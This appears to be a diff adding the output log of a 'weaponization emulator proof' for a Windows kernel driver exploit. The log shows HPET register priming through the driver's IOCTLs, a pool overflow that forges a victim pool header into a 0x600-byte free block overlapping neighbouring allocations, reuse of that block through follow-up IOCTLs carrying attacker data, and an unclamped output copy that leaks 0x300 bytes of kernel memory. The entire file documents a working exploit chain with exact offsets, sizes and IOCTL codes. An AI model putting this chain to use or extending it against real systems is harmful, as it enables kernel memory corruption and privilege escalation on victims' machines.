@@ -1,0 +1,30 @@
+=== 0x89FF2460 weaponization emulator proof ===
+modelled pool page first_off=0x0, cacheline=0x40, N=0xd0
+[1] HPET priming through real driver IOCTLs 0x201C (after 0x248C):
+    HPET+0x0f0 (main counter    ) <- 0x1122334455667788 readback=0x1122334455667788 OK
+    HPET+0x110 (timer0 FSB route) <- 0xaabbccddeeff0011 readback=0xaabbccddeeff0011 OK
+    HPET+0x130 (timer1 FSB route) <- 0x0f1e2d3c4b5a6978 readback=0x0f1e2d3c4b5a6978 OK
+    HPET+0x150 (timer2 FSB route) <- 0x8877665544332211 readback=0x8877665544332211 OK
+    general-config 0x10 <- 0 -> readback 0x0 (HPET counter stopped; QEMU keeps only ENABLE/LEGACY bits)
+[2] N=0xd0 -> raw block B=0x120; overflow size=d+0x10 overwrites exact 16-byte next raw header:
+    idx=0: pad=0x30 d=0x0e0 selector=0xfed00010 (S+d=HPET+0x0f0 main counter)
+           victim raw hdr before=00001202544354560000000000000000 after=00006002544354560000000000000000
+           victim P=0x400000140 simulated ExFreePoolWithTag sees BlockSize=0x60->0x600 bytes PoolType=0x6 Tag='TCTV' cache_path=True
+    idx=1: pad=0x10 d=0x100 selector=0xfed00010 (S+d=HPET+0x110 timer0 FSB route)
+           victim raw hdr before=00001202544354560000000000000000 after=00006002544354560000000000000000
+           victim P=0x400000280 simulated ExFreePoolWithTag sees BlockSize=0x60->0x600 bytes PoolType=0x6 Tag='TCTV' cache_path=True
+    idx=2: pad=0x30 d=0x0e0 selector=0xfed00010 (S+d=HPET+0x0f0 main counter)
+           victim raw hdr before=00001202544354560000000000000000 after=00006002544354560000000000000000
+           victim P=0x400000380 simulated ExFreePoolWithTag sees BlockSize=0x60->0x600 bytes PoolType=0x6 Tag='TCTV' cache_path=True
+    idx=3: pad=0x10 d=0x100 selector=0xfed00010 (S+d=HPET+0x110 timer0 FSB route)
+           victim raw hdr before=00001202544354560000000000000000 after=00006002544354560000000000000000
+           victim P=0x4000004c0 simulated ExFreePoolWithTag sees BlockSize=0x60->0x600 bytes PoolType=0x6 Tag='TCTV' cache_path=True
+    forged header qword H=0x5654435402600000 = [PreviousSize=0, PoolIndex=0, BlockSize=0x60, PoolType=0x06, PoolTag='CTVT'] + 8 zero bytes
+[3] forged free block spans 0x600 bytes from victim raw header; overlaps class-0x120 blocks at offsets:
+    0x0, 0x120, 0x240, 0x360, 0x480, 0x5a0
+    A follow-up request whose raw block is 0x600 (e.g. 0x2454/0x2464 with Ebx=0x5e0 -> v21=0x5e8 -> block 0x5f8->0x600, attacker data copied by memcpy_s;
+    or a METHOD_BUFFERED SystemBuffer with N=0x5b0) reuses this free block at the victim address and writes attacker bytes across 0x5e0/0x5b0 bytes over the following blocks.
+[4] Information copy to user output (nt IopCompleteRequest @0x140283672 copies Irp->IoStatus.Information bytes unclamped):
+    OutputBufferLength=8, IoStatus.Information=0x300, bytes copied to user buffer=0x300, first16=01a28680809698000000000000000000
+    (HPET caps at 0xFED00000 = 01a2868080969800 = 0x009896808086a201)
+=== proof done ===
